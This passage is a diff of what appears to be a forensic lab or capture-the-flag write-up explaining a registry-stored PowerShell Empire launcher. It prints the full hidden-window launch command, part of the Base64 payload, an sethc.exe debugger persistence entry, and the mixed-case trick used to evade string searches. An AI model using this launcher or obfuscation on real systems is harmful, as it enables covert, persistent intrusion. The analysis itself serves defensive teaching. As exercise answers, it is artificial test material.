@@ -719,12 +719,33 @@ The table for the question: `Where in the registry was the payload stored?`
 | Event 2 | HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe\Debugger | A readable PowerShell command |
 
 - **Breaking down the launch code** (`"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -c "$x=$((gp HKLM:Software\Microsoft\Network debug).debug);start -Win Hidden -A \"-enc $x\" powershell";exit;`):
-  - `gp` = `Get-ItemProperty`: reads the `debug` value into `$x`.
-  - `start` = `Start-Process`, with `-Win Hidden` (no window) and `-A "-enc $x"`: runs a new hidden PowerShell with the Base64 payload.
-  - `exit` closes the first PowerShell.
-  - The aliases are a light form of obfuscation.
-- **Base64 of PowerShell:** `-enc` expects Base64 of **UTF-16LE** text (every character followed by a zero byte), so the encoding contains many `A` characters at regular intervals. It starts with `SQB` when the script starts with `I`, and with `JAB` when it starts with `$`. Here it decodes to `IF($PSVeRSIONTAbLe...` (mixed case as obfuscation), which matches the start of an **Empire** launcher.
+	- ​​What it says: Read the hidden code from the Registry, and execute it in a new, hidden PowerShell instance.
+ 	- `"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"`: The software being run is PowerShell, from its correct path. The path is enclosed in quotation marks.
+  	- `-c`: Command shortcut: "Run the commands inside the quotation marks that follow me." There are two commands being executed, separated by a semicolon (;).
+  	- Command 1: Reading the payload from the Registry - `$x=$((gp HKLM:Software\Microsoft\Network debug).debug)`:
+  		- `gp`: Short form of Get-ItemProperty: a command that reads values ​​from the Registry
+  	 	- `HKLM:Software\Microsoft\Network`: The key being read from. HKLM: is PowerShell's way of accessing HKEY_LOCAL_MACHINE, as if it were a drive like C:
+  	  	- `debug`: The name of the entry being read from the key
+  	  	- `( ... ).debug`: The command returns a "package" of information. `.debug` extracts only the `debug` value from it—that is, the encoded code (SQBGACg...)
+  	  	- `$( ... )`: Calculates the contents and returns the result
+  	  	- `$x=`: Stores the result in a variable named $x
+  	So, command 1 says: "Read the data for the 'debug' value from the key HKLM\SOFTWARE\Microsoft\Network, and store it in $x." Now, $x contains the obfuscated code.
+	- Command 2: Executing the payload: `start -Win Hidden -A \"-enc $x\" powershell`
+ 		- `start`: Short for Start-Process: a command that launches a new process
+   		- `-Win Hidden`: Short for -WindowStyle Hidden: run it without a window, so the user doesn't see anything.
+     	- `-A`: Short for ArgumentList: The parameters passed to the new process
+      	- `\"-enc $x\"`: The parameter itself: -enc ("the code is Base64-encoded; decode and execute it"), followed by $x—the code from the Registry.
+      	- `powershell`: Which process to launch: Launch a new PowerShell process (so that the malicious code continues to run separately in the background—without a window and without the user noticing).
+  So, command 2 says: Launch a new, hidden PowerShell instance, and have it execute the encoded code from $x.
+- `exit`: It closes the first PowerShell instance. Having fulfilled its role (reading and executing), the malicious code continues to run within a second, hidden PowerShell instance. This ensures that no open window or unnecessary process remains.
 
+- `SQBGACgAJABQAFMAVgBlAFIAUwBJAE8ATgBUAEEAYgBMAGUA...`
+	- **What was found:** In the Registry, within the `Details` field, there was a long, unreadable sequence. This is the malicious code itself, albeit disguised.
+	- **The disguise is Base64:** The attacker converted the PowerShell code into a sequence of letters, numbers, `+` signs, and `/` characters. This is not encryption protected by a password; anyone familiar with the method can convert it back—much like Morse code. The disguise is intended solely to hide the code from human eyes and simple searches. The `-enc` parameter instructs PowerShell to decode the content and execute it.
+	- **How ​​to identify it as PowerShell:** The sequence contains many instances of the letter "A." This occurs because Windows inserts a "blank space" after every character in the code; during the Base64 conversion, each of these blank spaces becomes an "A."
+	- **The beginning reveals the first character:** `SQB` indicates that the code starts with "I," while `JAB` indicates that it begins with "$." These are common "fingerprints." The sequence under investigation begins with `SQB`. 5. **What lies beneath the obfuscation:** The code begins with `IF($PSVeRSIONTAbLe...`, which is a check for the version of PowerShell installed on the machine. The casing (uppercase and lowercase letters) is intentionally randomized. This makes no difference to PowerShell, but a security tool searching for the exact string `PSVersionTable` would fail to find it.
+	- **Connection to Empire:** The Empire launcher code begins with this exact check. This aligns with the fact that the machine connected to an `empirec2` server.
+ 
 ### Investigation 3.2
 
 | Question | Answer |
